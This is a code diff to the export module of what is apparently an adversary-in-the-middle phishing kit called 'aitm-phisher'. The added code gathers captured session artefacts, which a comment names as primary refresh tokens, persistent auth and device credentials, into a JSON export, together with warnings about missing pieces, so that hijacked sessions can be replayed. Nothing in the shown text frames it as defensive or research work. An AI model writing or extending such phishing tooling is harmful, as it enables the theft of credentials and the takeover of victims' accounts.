@@ -12,6 +12,7 @@
 const http = require('http');
 const crypto = require('crypto');
 const { CookieJar } = require('./proxy/cookies');
+const { sessionWarnings } = require('./session-indicators');
 
 function jarFromSnapshot(snapshot, sessionId) {
   const jar = new CookieJar({ id: sessionId });
@@ -33,6 +34,13 @@ function buildJsonExport({ session, phishlet, snapshot, cookies, request }) {
   for (const c of session.captures || []) {
     if (c.kind === 'token') tokens[c.name] = c.value;
   }
+  // Session artefacts (PRT, persistent auth, device credentials) are separated
+  // from one-off tokens: these are what make the session reusable, and the
+  // warnings say whether anything important is missing.
+  const sessionArtefacts = {};
+  for (const c of session.captures || []) {
+    if (c.kind === 'session' && !(c.name in sessionArtefacts)) sessionArtefacts[c.name] = c.value;
+  }
   return {
     format: 'aitm-phisher/session@1',
     exportedAt: new Date().toISOString(),
@@ -53,6 +61,8 @@ function buildJsonExport({ session, phishlet, snapshot, cookies, request }) {
     },
     credentials: creds,
     tokens,
+    sessionArtefacts,
+    warnings: sessionWarnings(session, cookies),
     cookies: (cookies || []).map((c) => ({
       name: c.name,
       value: c.value,
